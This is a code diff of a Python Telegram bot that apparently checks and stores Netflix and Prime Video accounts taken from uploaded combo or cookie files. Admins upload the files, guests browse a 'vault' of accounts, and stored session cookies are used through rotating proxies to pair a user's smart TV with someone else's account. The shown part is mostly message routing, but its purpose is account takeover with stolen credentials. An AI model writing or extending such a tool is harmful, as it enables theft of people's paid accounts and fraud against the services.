+        PENDING.setdefault(chat_id, {})["tv"] = (svc, idx)
+        send_message(chat_id, "📺 Send the <b>6-character</b> TV code now.")
+        return
+
+
+# ======================================================================
+# MESSAGE ROUTER
+# ======================================================================
+def on_message(msg):
+    chat_id = msg["chat"]["id"]
+    user = msg.get("from") or {}
+    text = (msg.get("text") or "").strip()
+
+    if "document" in msg:
+        if not is_admin(chat_id):
+            send_message(chat_id, "⛔ Checking is admin-only. You can still browse:",
+                         [[{"text": "📂 Netflix", "callback_data": "v|nf|all|0"},
+                           {"text": "📂 Prime", "callback_data": "v|pv|all|0"}]])
+            return
+        handle_document(chat_id, msg["document"])
+        return
+
+    if text.startswith("/"):
+        cmd = text.split()[0].lower().lstrip("/").split("@")[0]
+        if cmd in ("start", "menu"):
+            cmd_start(chat_id, user)
+        elif cmd == "help":
+            cmd_help(chat_id)
+        elif cmd == "netflix":
+            PENDING.setdefault(chat_id, {})["svc"] = "nf"
+            send_message(chat_id, "🔴 Netflix selected. Send .txt / .zip / .rar."
+                         if is_admin(chat_id) else "🔴 Netflix selected. Browsing only for guests.")
+        elif cmd == "prime":
+            PENDING.setdefault(chat_id, {})["svc"] = "pv"
+            send_message(chat_id, "🔵 Prime Video selected. Send .txt / .zip / .rar."
+                         if is_admin(chat_id) else "🔵 Prime Video selected. Browsing only for guests.")
+        elif cmd == "accounts":
+            send_message(chat_id, "📂 Choose a vault:", [[
+                {"text": "🔴 Netflix", "callback_data": "v|nf|all|0"},
+                {"text": "🔵 Prime", "callback_data": "v|pv|all|0"}]])
+        elif cmd == "resetseen":
+            cmd_reset(chat_id, None)
+        elif cmd == "resetsvc":
+            arg = text.split()[1].lower() if len(text.split()) > 1 else ""
+            if arg in ("nf", "netflix"):
+                cmd_reset(chat_id, "nf")
+            elif arg in ("pv", "prime"):
+                cmd_reset(chat_id, "pv")
+            else:
+                send_message(chat_id, "Usage: /resetsvc nf  or  /resetsvc pv")
+        elif cmd == "stats":
+            cmd_stats(chat_id)
+        elif cmd == "ping":
+            send_message(chat_id, "🏓 pong")
+        else:
+            cmd_help(chat_id)
+        return
+
+    pending = PENDING.get(chat_id) or {}
+    if pending.get("tv") and text:
+        svc, idx = pending.pop("tv")
+        items = load_vault(chat_id, svc)
+        if idx >= len(items):
+            send_message(chat_id, "❌ Account vanished.")
+            return
+        wait = send_message(chat_id, "📺 Pairing <code>%s</code>…" % esc(text))
+        result = pair_smart_tv(items[idx].get("cookie", ""), text, next_proxy())
+        if result.get("success"):
+            send_message(chat_id, "✅ TV activated with code <code>%s</code>." % esc(text))
+        else:
+            send_message(chat_id, "❌ %s" % esc(result.get("error", "failed")))
+
+
+# ======================================================================
+# MAIN LOOP
+# ======================================================================
+def set_commands():
+    api("setMyCommands", commands=[
+        {"command": "start", "description": "Main menu"},
+        {"command": "netflix", "description": "Check Netflix"},
+        {"command": "prime", "description": "Check Prime Video"},
+        {"command": "accounts", "description": "Browse vault"},
+        {"command": "resetseen", "description": "Clear duplicate history"},
+        {"command": "stats", "description": "Stored counts"},
+        {"command": "help", "description": "Help"},
+    ])
+
+
+def main():
+    load_proxies()
+    me = api("getMe") or {}
+    log("bot up: @%s" % me.get("username"))
+    set_commands()
+    offset = 0
     while True:
         try:
-            updates = tg("getUpdates", timeout=60, offset=offset,
-                         allowed_updates=json.dumps(["message", "callback_query"]))
-            for u in updates.get("result") or []:
-                offset = u["update_id"] + 1
-                if u.get("callback_query"):
-                    cb = u["callback_query"]
-                    if (cb.get("data") or "").startswith("s|"):
-                        handle_ui_callback(cb)
-                    else:
-                        handle_callback(cb)
-                    continue
-                m = u.get("message") or {}
-                chat_id = (m.get("chat") or {}).get("id")
-                if not chat_id or not is_authorized(chat_id):
-                    if chat_id:
-                        send_message(chat_id, "⛔ Not authorized.")
-                    continue
-                first = ((m.get("from") or {}).get("first_name") or "there")
-                if m.get("document"):
-                    handle_document(chat_id, m["document"])
-                elif m.get("text"):
-                    handle_command(chat_id, m["text"].strip(), first)
-        except Exception as exc:
-            log(f"poll error: {exc}")
-            time.sleep(3)
+            updates = api("getUpdates", offset=offset, timeout=40,
+                          allowed_updates=["message", "callback_query"])
+            for upd in updates or []:
+                offset = upd["update_id"] + 1
+                try:
+                    if "callback_query" in upd:
+                        on_callback(upd["callback_query"])
+                    elif "message" in upd:
+                        on_message(upd["message"])
+                except Exception:
+                    log("handler error:\n" + traceback.format_exc())
+        except KeyboardInterrupt:
+            break
+        except Exception:
+            log("poll error:\n" + traceback.format_exc())
+            time.sleep(2)
 
 
 if __name__ == "__main__":
-    if os.environ.get("BOT_MODE", "1") == "1":
-        try:
-            run_telegram_bot()
-        except KeyboardInterrupt:
-            print("\nStopped.")
-    else:
-        try:
-            main()
-        except KeyboardInterrupt:
-            print("\nStopped.")
+    main()
